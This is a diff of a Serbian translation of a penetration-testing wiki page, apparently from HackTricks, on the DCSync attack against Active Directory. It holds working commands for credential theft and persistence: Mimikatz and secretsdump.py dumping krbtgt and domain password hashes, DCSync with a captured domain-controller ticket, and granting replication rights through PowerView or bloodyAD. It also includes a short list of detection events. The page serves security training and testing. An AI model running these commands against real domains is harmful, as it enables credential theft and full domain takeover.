@@ -4,24 +4,24 @@
 
 ## DCSync
 
-Dozvola **DCSync** podrazumeva posedovanje sledećih dozvola nad samim domenom: **DS-Replication-Get-Changes**, **Replicating Directory Changes All** i **Replicating Directory Changes In Filtered Set**.<sup>[[3]](#references)</sup>
+Дозвола **DCSync** подразумева следеће дозволе над самим доменом: **DS-Replication-Get-Changes**, **Replicating Directory Changes All** и **Replicating Directory Changes In Filtered Set**.<sup>[[3]](#references)</sup>
 
-**Važne napomene o DCSync-u:**
+**Важне напомене о DCSync-у:**
 
-- **DCSync attack simulira ponašanje Domain Controller-a i traži od drugih Domain Controller-a da repliciraju informacije** koristeći Directory Replication Service Remote Protocol (MS-DRSR). Pošto je MS-DRSR validna i neophodna funkcija Active Directory-ja, ne može se isključiti niti onemogućiti.
-- Podrazumevano, samo grupe **Domain Admins, Enterprise Admins, Administrators i Domain Controllers** imaju potrebne privilegije.
-- U praksi, za **full DCSync** potrebne su dozvole **`DS-Replication-Get-Changes` + `DS-Replication-Get-Changes-All`** nad kontekstom imenovanja domena. `DS-Replication-Get-Changes-In-Filtered-Set` se često delegira zajedno s njima, ali je samostalno relevantnija za sinhronizaciju **poverljivih atributa / atributa filtriranih za RODC** (na primer, tajni podaci u starijem LAPS stilu) nego za potpuno izvlačenje krbtgt podataka.<sup>[[2]](#references)</sup>
-- Ako se lozinke nekih naloga čuvaju koristeći reverzibilno šifrovanje, u Mimikatz-u postoji opcija za prikazivanje lozinke u čistom tekstu.
+- **DCSync напад опонаша понашање контролера домена и тражи од других контролера домена да реплицирају информације** помоћу удаљеног протокола услуге репликације директоријума (MS-DRSR). Пошто је MS-DRSR важећа и неопходна функција услуге Active Directory, није могуће искључити је или онемогућити.
+- Подразумевано, само групе **Domain Admins, Enterprise Admins, Administrators и Domain Controllers** имају потребне привилегије.
+- У пракси, за **пуни DCSync** потребне су дозволе **`DS-Replication-Get-Changes` + `DS-Replication-Get-Changes-All`** над контекстом именовања домена. `DS-Replication-Get-Changes-In-Filtered-Set` се често делегира заједно са њима, али је сама по себи релевантнија за синхронизацију **поверљивих атрибута / атрибута које филтрира RODC** (на пример, тајни подаци у старом стилу LAPS-а) него за потпуно преузимање krbtgt-а.<sup>[[2]](#references)</sup>
+- Ако су лозинке налога сачуване уз реверзибилно шифровање, Mimikatz нуди опцију за приказивање лозинке у отвореном тексту.
 
-### Enumeracija
+### <span class="translation-source-anchor" id="enumeration"></span>Enumeracija
 
-Proverite ko ima ove dozvole pomoću `powerview`:
+Проверите ко има ове дозволе помоћу алатке `powerview`:
 
 ```bash
 Get-ObjectAcl -DistinguishedName "dc=dollarcorp,dc=moneycorp,dc=local" -ResolveGUIDs | ?{($_.ObjectType -match 'replication-get') -or ($_.ActiveDirectoryRights -match 'GenericAll') -or ($_.ActiveDirectoryRights -match 'WriteDacl')}
 ```
 
-Ako želite da se fokusirate na **principe koji nisu podrazumevani** i imaju DCSync prava, izostavite ugrađene grupe koje imaju mogućnost replikacije i pregledajte samo neočekivane subjekte kojima su dodeljena prava:
+Ако желите да се усредсредите на **неподразумеване принципале** који имају DCSync права, изузмите уграђене групе које могу да врше репликацију и проверите само неочекиване носиоце дозвола:
 
 ```powershell
 $domainDN = "DC=dollarcorp,DC=moneycorp,DC=local"
@@ -35,13 +35,13 @@ Get-ObjectAcl -DistinguishedName $domainDN -ResolveGUIDs |
   Select-Object IdentityReference,ObjectType,ActiveDirectoryRights
 ```
 
-### Exploit lokalno
+### <span class="translation-source-anchor" id="exploit-locally"></span>Локално искоришћавање
 
 ```bash
 Invoke-Mimikatz -Command '"lsadump::dcsync /user:dcorp\krbtgt"'
 ```
 
-### Eksploatacija na daljinu
+### <span class="translation-source-anchor" id="exploit-remotely"></span>Удаљено искоришћавање
 
 ```bash
 secretsdump.py -just-dc <user>:<password>@<ipaddress> -outputfile dcsync_hashes
@@ -53,7 +53,7 @@ secretsdump.py -just-dc <user>:<password>@<ipaddress> -outputfile dcsync_hashes
 [-history] #To dump password history, may be helpful for offline password cracking
 ```
 
-Praktični primeri ograničenog opsega:<sup>[[1]](#references)</sup>
+Практични примери са ограниченим опсегом:<sup>[[1]](#references)</sup>
 
 ```bash
 # Only the krbtgt account
@@ -66,11 +66,11 @@ secretsdump.py -just-dc-ntlm -ldapfilter '(adminCount=1)' <DOMAIN>/<USER>:<PASSW
 secretsdump.py -just-dc-ntlm -history -pwd-last-set -user-status <DOMAIN>/<USER>:<PASSWORD>@<DC_IP>
 ```
 
-### DCSync pomoću uhvaćenog TGT-a računara DC-a (ccache)
+### <span class="translation-source-anchor" id="dcsync-using-a-captured-dc-machine-tgt-ccache"></span>DCSync помоћу ухваћеног TGT-а машине DC-а (ccache)
 
-Pri proveri servisa na kontroleru domena, razlikujte njegov lokalni servisni identitet od mrežnog identiteta. [Microsoft dokumentuje](https://learn.microsoft.com/en-us/sql/database-engine/configure-windows/configure-windows-service-accounts-and-permissions) da virtuelni nalozi SQL Server-a (`NT SERVICE\...`) pristupaju mrežnim resursima koristeći nalog računara hosta. Na kontroleru domena zbog toga nalog računara DC-a može biti relevantan pri proveri prava za replikaciju, ali samo pristup servisu ne potvrđuje da postoji TGT računara koji se može izvesti, niti da se može koristiti za DCSync autentifikaciju. Proverite stvarni servisni identitet, kontekst odlazne autentifikacije, dostupne tikete ili akreditive i efektivna prava za replikaciju pre nego što ovo smatrate mogućim putem.
+Приликом анализе услуге на контролеру домена, разликујте њен локални идентитет услуге од мрежног идентитета. [Microsoft наводи](https://learn.microsoft.com/en-us/sql/database-engine/configure-windows/configure-windows-service-accounts-and-permissions) да виртуелни налози услуга SQL Server-а (`NT SERVICE\...`) приступају мрежним ресурсима као налог рачунара домаћина. На контролеру домена то може учинити налог машине DC-а релевантним при провери права репликације, али само присуство на услузи не доказује да је могуће извезти TGT машине нити да постоји употребљива аутентификација за DCSync. Пре него што ово сматрате могућим путем, проверите стварни идентитет услуге, контекст одлазне аутентификације, доступну улазницу или акредитиве и ефективна права репликације.
 
-U scenarijima unconstrained-delegation export-mode možete uhvatiti TGT računara kontrolera domena (npr., `DC1$@DOMAIN` za `krbtgt@DOMAIN`). Zatim možete koristiti taj ccache za autentifikaciju kao DC i obaviti DCSync bez lozinke.<sup>[[5]](#references)</sup>
+У сценаријима режима извоза са неограниченом делегацијом можете ухватити TGT машине контролера домена (нпр. `DC1$@DOMAIN` за `krbtgt@DOMAIN`). Затим можете да употребите тај ccache за аутентификацију као DC и извршите DCSync без лозинке.<sup>[[5]](#references)</sup>
 
 ```bash
 # Generate a krb5.conf for the realm (helper)
@@ -86,55 +86,55 @@ KRB5CCNAME=DC1$@DOMAIN.TLD_krbtgt@DOMAIN.TLD.ccache \
   secretsdump.py -just-dc -k -no-pass <DOMAIN>/ -dc-ip <DC_IP>
 ```
 
-Operativne napomene:
+Napomene za rad:
 
-- **Impacket-ov Kerberos put prvo pristupa SMB-u** pre DRSUAPI poziva. Ako okruženje sprovodi **SPN target name validation**, full dump možda neće uspeti uz poruku `Policy SPN target name validation might be restricting full DRSUAPI dump. Try -just-dc-user`.
-- U tom slučaju, prvo zatražite **`cifs/<dc>`** service ticket za ciljni DC ili odmah pređite na **`-just-dc-user`** za nalog koji vam je potreban.
-- Kada imate samo niža replikaciona prava, sinhronizacija u LDAP/DirSync stilu i dalje može da otkrije **confidential** ili **RODC-filtered** atribute (na primer, zastareli `ms-Mcs-AdmPwd`) bez potpune replikacije krbtgt.<sup>[[2]](#references)</sup>
+- **Impacket-ов Kerberos пут најпре приступа SMB-у** , пре позива DRSUAPI-ја. Ако је у окружењу омогућена **провера ваљаности циљног имена SPN-а**, потпуно преузимање може да не успе уз `Policy SPN target name validation might be restricting full DRSUAPI dump. Try -just-dc-user`.
+- У том случају затражите **`cifs/<dc>`** улазницу услуге за циљни DC или употребите **`-just-dc-user`** као резервну опцију за налог који вам је одмах потребан.
+- Kada imate samo niža prava za replikaciju, sinhronizacija u stilu LDAP/DirSync i dalje može da otkrije atribute **poverljive** ili **filtrirane za RODC** (na primer, zastareli `ms-Mcs-AdmPwd`) bez potpune replikacije krbtgt.<sup>[[2]](#references)</sup>
 
-`-just-dc` generiše 3 fajla:
+`-just-dc` generiše 3 datoteke:
 
-- jedan sa **NTLM hash-evima**
-- jedan sa **Kerberos ključevima**
-- jedan sa cleartext lozinkama iz NTDS-a za sve naloge kod kojih je omogućena [**reversible encryption**](https://docs.microsoft.com/en-us/windows/security/threat-protection/security-policy-settings/store-passwords-using-reversible-encryption). Korisnike sa uključenom reversible encryption možete pronaći pomoću
+- jednu sa **NTLM heševima**
+- jednu sa **Kerberos ključevima**
+- jednu sa lozinkama u čistom tekstu iz NTDS-a za sve naloge za koje je omogućeno [**reverzibilno šifrovanje**](https://docs.microsoft.com/en-us/windows/security/threat-protection/security-policy-settings/store-passwords-using-reversible-encryption). Korisnike sa reverzibilnim šifrovanjem možete pronaći pomoću
 
   ```bash
   Get-DomainUser -Identity * | ? {$_.useraccountcontrol -like '*ENCRYPTED_TEXT_PWD_ALLOWED*'} |select samaccountname,useraccountcontrol
   ```
 
-### Persistence
+### <span class="translation-source-anchor" id="persistence"></span>Перзистентност
 
-Ako ste administrator domena, ove dozvole možete dodeliti bilo kom korisniku pomoću PowerView-a:<sup>[[3]](#references)</sup>
+Ako ste administrator domena, pomoću PowerView-a možete da dodelite ove dozvole bilo kom korisniku:<sup>[[3]](#references)</sup>
 
 ```bash
 Add-ObjectAcl -TargetDistinguishedName "dc=dollarcorp,dc=moneycorp,dc=local" -PrincipalSamAccountName username -Rights DCSync -Verbose
 ```
 
-Linux operateri mogu isto da urade pomoću `bloodyAD`:
+Operateri na Linuxu mogu isto da urade pomoću alata `bloodyAD`:
 
 ```bash
 bloodyAD --host <DC_IP> -d <DOMAIN> -u <USER> -p '<PASSWORD>' add dcsync <TRUSTEE>
 ```
 
-Zatim možete da proverite da li su korisniku ispravno dodeljene 3 privilegije tako što ćete ih potražiti u izlazu komande (nazive privilegija trebalo bi da vidite u polju "ObjectType"):
+Zatim možete da **proverite da li su korisniku ispravno dodeljene** 3 privilegije tako što ćete ih potražiti u izlazu naredbe (trebalo bi da vidite nazive privilegija u polju „ObjectType“):
 
 ```bash
 Get-ObjectAcl -DistinguishedName "dc=dollarcorp,dc=moneycorp,dc=local" -ResolveGUIDs | ?{$_.IdentityReference -match "student114"}
 ```
 
-### Ublažavanje
+### <span class="translation-source-anchor" id="mitigation"></span>Ублажавање ризика
 
-- Security Event ID 4662 (Politika revizije za objekat mora biti omogućena) – Izvršena je operacija nad objektom<sup>[[4]](#references)</sup>
-- Security Event ID 5136 (Politika revizije za objekat mora biti omogućena) – Izmenjen je objekat direktorijumske usluge
-- Security Event ID 4670 (Politika revizije za objekat mora biti omogućena) – Promenjene su dozvole za objekat
-- AD ACL Scanner - Kreirajte i upoređujte izveštaje o ACL-ovima. [https://github.com/canix1/ADACLScanner](https://github.com/canix1/ADACLScanner)
+- Bezbednosni događaj ID 4662 (pravilo nadzora za objekat mora biti omogućeno) – Izvršena je operacija nad objektom<sup>[[4]](#references)</sup>
+- Bezbednosni događaj ID 5136 (pravilo nadzora za objekat mora biti omogućeno) – Izmenjen je objekat usluge direktorijuma
+- Bezbednosni događaj ID 4670 (pravilo nadzora za objekat mora biti omogućeno) – Promenjene su dozvole za objekat
+- AD ACL Scanner – Kreirajte i uporedite izveštaje o ACL-ovima. [https://github.com/canix1/ADACLScanner](https://github.com/canix1/ADACLScanner)
 
-## <span class="translation-source-anchor" id="references"></span>Литература
+## <span class="translation-source-anchor" id="references"></span>Literatura
 
-- [1] [Impacket dnevnik izmena](https://github.com/fortra/impacket/blob/master/ChangeLog.md)
-- [2] [DirSync: Korišćenje dozvola za replikaciju Get-Changes i Get-Changes-In-Filtered-Set](https://simondotsh.com/infosec/2022/07/11/dirsync.html)
-- [3] [DCSync: Izvlačenje hash vrednosti lozinki sa kontrolera domena](https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/dump-password-hashes-from-domain-controller-with-dcsync)
+- [1] [Impacket – dnevnik promena](https://github.com/fortra/impacket/blob/master/ChangeLog.md)
+- [2] [DirSync: korišćenje prava Replication Get-Changes i Get-Changes-In-Filtered-Set](https://simondotsh.com/infosec/2022/07/11/dirsync.html)
+- [3] [DCSync: izdvajanje heševa lozinki sa kontrolera domena](https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/dump-password-hashes-from-domain-controller-with-dcsync)
 - [4] [DCSync](https://yojimbosecurity.ninja/dcsync/)
-- [5] [HTB: Delegate — akreditivi iz SYSVOL → ciljano Kerberoast → neograničena delegacija → DCSync do DA](https://0xdf.gitlab.io/2025/09/12/htb-delegate.html)
+- [5] [HTB: Delegate — akreditivi iz SYSVOL-a → ciljano Kerberoast napadanje → neograničena delegacija → DCSync do administratora domena](https://0xdf.gitlab.io/2025/09/12/htb-delegate.html)
 
 {{#include ../../banners/hacktricks-training.md}}
